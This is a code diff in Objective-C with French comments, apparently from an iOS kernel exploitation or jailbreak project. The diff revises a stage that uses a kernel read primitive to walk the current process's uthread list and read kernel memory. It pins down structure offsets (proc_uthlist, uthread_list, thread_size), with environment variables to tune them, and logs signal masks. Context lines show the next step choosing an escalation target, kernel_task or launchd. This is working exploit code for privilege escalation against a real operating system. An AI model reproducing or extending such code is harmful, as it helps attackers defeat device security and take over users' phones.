@@ -1675,7 +1675,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v162: B1b -- MESURE PURE: le thread_ro d'un thread, et sa structure.
+    // v164: B1b -- MESURE PURE: marche de la liste des uthread de notre proc.
+    // Les notes v162 ci-dessous sont conservees pour l'historique ; le bloc S2
+    // a ete remplace par la marche de liste (voir plus bas).
     //
     // Le moteur duo (RCAcquireTargetTaskPort, duo_milestone.m:7318) lit, pour le
     // premier thread de la tache cible :
@@ -1727,6 +1729,19 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     if (troChunk < 0) troChunk = 0;
     if (troChunk > 1) troChunk = 1;
 
+    // v164 : offsets de la liste des uthread, pilotables sans rebuild.
+    NSString *uheadEnv = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_UHEAD"];
+    long uhead = uheadEnv.length ? strtol(uheadEnv.UTF8String, NULL, 0) : 0x90;
+    if (uhead < 0) uhead = 0x90;
+    if (uhead > 0x800) uhead = 0x800;
+
+    NSString *ulinkEnv = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_ULINK"];
+    long ulink = ulinkEnv.length ? strtol(ulinkEnv.UTF8String, NULL, 0) : 0x118;
+    if (ulink < 0) ulink = 0x118;
+    if (ulink > 0x800) ulink = 0x800;
+
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
         if (v & kSign39) v |= ~kVA39;
@@ -1758,7 +1773,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v162 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v164 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1834,75 +1849,121 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S2: l'objet a thread+troOffset, puis son dump borne =====
+        // ===== S2 (v164): marche de la liste des uthread de NOTRE proc =====
+        //
+        // Objectif : trancher trois offsets d'un seul coup.
+        //   proc_uthlist = 0x90   (fork + table A19 Cyanide)
+        //   uthread_list = 0x118  (fork + table A19 Cyanide)
+        //   thread_size  = 0x5d0 (fork)  contre  0x5e8 (table A19)
+        //
+        // v154 avait trouve un pointeur noyau a thread+0x6e8, soit exactement
+        // 0x5d0 + 0x118, mais l'invariant teste etait faux pour un maillon qui
+        // n'est pas a l'offset 0 de l'element : il fallait tester
+        //   tqe_prev(premier)   == &head.tqh_first   (proc + uhead)
+        //   tqe_prev(suivant)   == lien du precedent  (precedent + ulink)
+        //
+        // GARDE : on ne marche QUE tant que l'invariant tient.  Au premier
+        // echec on s'arrete net -- c'est exactement la regle qui a manque en
+        // v152 (lecture a premier + 0x450 sur une tete non verifiee).
         {
-            uint64_t rawTro = 0;
-            if (!safe(thread + (uint64_t)troOffset) ||
-                krw_kreadbuf(thread + (uint64_t)troOffset, &rawTro,
-                             sizeof(rawTro)) != KRWStatusOK) {
+            uint64_t headAddr = p + (uint64_t)uhead;
+            uint64_t rawFirst = 0;
+            if (!safe(headAddr) ||
+                krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) !=
+                    KRWStatusOK) {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S2 ABORT thread+%#lx illisible", troOffset]];
+                    @"S2 ABORT proc+%#lx illisible", uhead]];
                 goto b1b_done;
             }
             b1bOps++;
-            uint64_t tro = dec39(rawTro);
+            uint64_t cur = dec39(rawFirst);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S2 thread+%#lx raw=%#llx tro=%#llx canon=%d ops=%d",
-                troOffset, rawTro, tro, safe(tro) ? 1 : 0, b1bOps]];
-            if (!safe(tro)) {
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S2_ABORT thread+%#lx n est pas un pointeur", troOffset]];
+                @"S2 head=%#llx first_raw=%#llx first=%#llx canon=%d ops=%d",
+                headAddr, rawFirst, cur, safe(cur) ? 1 : 0, b1bOps]];
+            if (!safe(cur)) {
+                [self writeRunLog:@"S2 ABORT premier element non canonique"];
                 goto b1b_done;
             }
-            uint64_t base = tro + (uint64_t)troChunk * 0x100;
-            int nOwner = 0, nTask = 0;
-            for (int r = 0; r < 16 && b1bOps < B1B_BUDGET - 2; r++) {
-                uint64_t addr = base + (uint64_t)r * 16;
-                if (!safe(addr)) continue;
+
+            uint64_t expectedPrev = headAddr;
+            int foundDelta = -1;
+            for (int i = 0; i < 20 && b1bOps < B1B_BUDGET - 2; i++) {
+                uint64_t linkAddr = cur + (uint64_t)ulink;
+                if (!safe(linkAddr)) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_STOP i=%d lien non canonique cur=%#llx", i, cur]];
+                    break;
+                }
                 uint64_t pair[2] = {0, 0};
-                if (krw_kreadbuf(addr, pair, sizeof(pair)) != KRWStatusOK) {
+                if (krw_kreadbuf(linkAddr, pair, sizeof(pair)) !=
+                    KRWStatusOK) {
                     b1bOps++;
-                    continue;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_STOP i=%d lecture du lien echouee cur=%#llx "
+                        @"ops=%d", i, cur, b1bOps]];
+                    break;
                 }
                 b1bOps++;
-                for (int k = 0; k < 2; k++) {
-                    uint64_t v = pair[k];
-                    uint64_t d = dec39(v);
-                    uint64_t off = (uint64_t)troChunk * 0x100 +
-                                   (uint64_t)r * 16 + (uint64_t)k * 8;
-                    BOOL isOwner = (d == thread);
-                    BOOL isTaskRef = (d == task);
+                uint64_t next = dec39(pair[0]);
+                uint64_t prev = dec39(pair[1]);
+                long long delta = (long long)(cur - thread);
+                BOOL invOK = (prev == expectedPrev);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S2_W i=%d cur=%#llx delta=%lld next=%#llx prev=%#llx "
+                    @"attendu=%#llx inv=%d ops=%d",
+                    i, cur, delta, next, prev, expectedPrev,
+                    invOK ? 1 : 0, b1bOps]];
+
+                if (delta >= 0 && delta < 0x1000) {
+                    foundDelta = (int)delta;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_W tro+%#04llx raw=%#llx dec=%#llx canon=%d "
-                        @"isOwner=%d isTask=%d",
-                        (unsigned long long)off, v, d, safe(d) ? 1 : 0,
-                        isOwner ? 1 : 0, isTaskRef ? 1 : 0]];
-                    if (isOwner) {
-                        nOwner++;
+                        @"S2_FOUND thread_size=%#x (element - thread)",
+                        foundDelta]];
+                    // uu_siglist (0xf4) et uu_sigmask (0xfc) tombent dans la
+                    // meme fenetre de 16 octets a partir de 0xf0.
+                    uint8_t sigbuf[16] = {0};
+                    if (safe(cur + 0xf0) &&
+                        krw_kreadbuf(cur + 0xf0, sigbuf, sizeof(sigbuf)) ==
+                            KRWStatusOK) {
+                        b1bOps++;
+                        uint32_t siglist = 0, sigmask = 0;
+                        memcpy(&siglist, sigbuf + 4, sizeof(siglist));
+                        memcpy(&sigmask, sigbuf + 12, sizeof(sigmask));
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"S2_FOUND thread_ro_owner=%#llx", 
-                            (unsigned long long)off]];
-                    }
-                    if (isTaskRef) {
-                        nTask++;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S2_FOUND thread_ro_task=%#llx",
-                            (unsigned long long)off]];
+                            @"S2_SIG uthread+0xf4 siglist=%#x sigmask=%#x "
+                            @"ops=%d", siglist, sigmask, b1bOps]];
                     }
                 }
+
+                if (!invOK) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_STOP i=%d invariant rompu -- arret", i]];
+                    break;
+                }
+                if (!next) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_END i=%d dernier element (next=0)", i]];
+                    break;
+                }
+                if (next == cur ||
+                    (next > cur ? next - cur : cur - next) > 0x4000000ULL) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_STOP i=%d next hors zone next=%#llx", i, next]];
+                    break;
+                }
+                expectedPrev = linkAddr;
+                cur = next;
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S2_RESULT tro=%#lx chunk=%ld nOwner=%d nTask=%d ops=%d "
-                @"budget=%d",
-                troOffset, troChunk, nOwner, nTask, b1bOps, B1B_BUDGET]];
+                @"S2_RESULT head=%#lx link=%#lx foundDelta=%d ops=%d budget=%d",
+                uhead, ulink, foundDelta, b1bOps, B1B_BUDGET]];
         }
-
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v162: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v164: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
